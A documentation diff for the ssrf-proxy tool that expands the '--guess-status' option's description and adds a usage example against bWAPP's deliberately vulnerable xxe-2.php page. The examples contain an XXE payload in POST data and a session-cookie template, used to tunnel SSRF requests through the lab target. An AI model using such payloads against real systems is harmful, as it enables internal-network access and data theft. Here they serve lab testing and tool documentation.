@@ -50,7 +50,7 @@ ssrf-proxy -u "http://bwapp.local/bWAPP/rlfi.php?ip=&language=xxURLxx"
 
 The `--strip=HEADERS` option removes the specified HTTP headers from the response. This can be useful to remove headers which hinder web browsing through the proxy (such as `content-disposition`), prevent `set-cookie` from setting new cookies, or remove inappropriate `transfer-encoding` headers).
 
-The `--guess-status` option attempts to guess the HTTP response status code.
+The `--guess-status` option attempts to guess the HTTP response status code and message.
 
 The `--guess-mime` option attempts to guess the response content type and set the appropriate Content-Type header. The content type is determined by the file extension of the request URI.
 
@@ -92,4 +92,15 @@ ssrf-proxy -u "http://bwapp.local/bWAPP/xxe-2.php"
   --method POST
   --post-data '<!DOCTYPE xxe [ <!ENTITY url SYSTEM "xxURLxx"> ]><reset><login>&url;</login></reset>'
   --rules urlencode
+```
+
+bee-box has PHP errors enabled by default. The `--guess-status` option takes advantage of PHP errors to infer the appropriate HTTP response status code and message.
+
+```sh
+ssrf-proxy -u "http://bwapp.local/bWAPP/xxe-2.php"
+  --cookie "PHPSESSID=<valid cookie>; security_level=0"
+  --method POST
+  --post-data '<!DOCTYPE xxe [ <!ENTITY url SYSTEM "xxURLxx"> ]><reset><login>&url;</login></reset>'
+  --rules urlencode
+  --guess-status
 ```
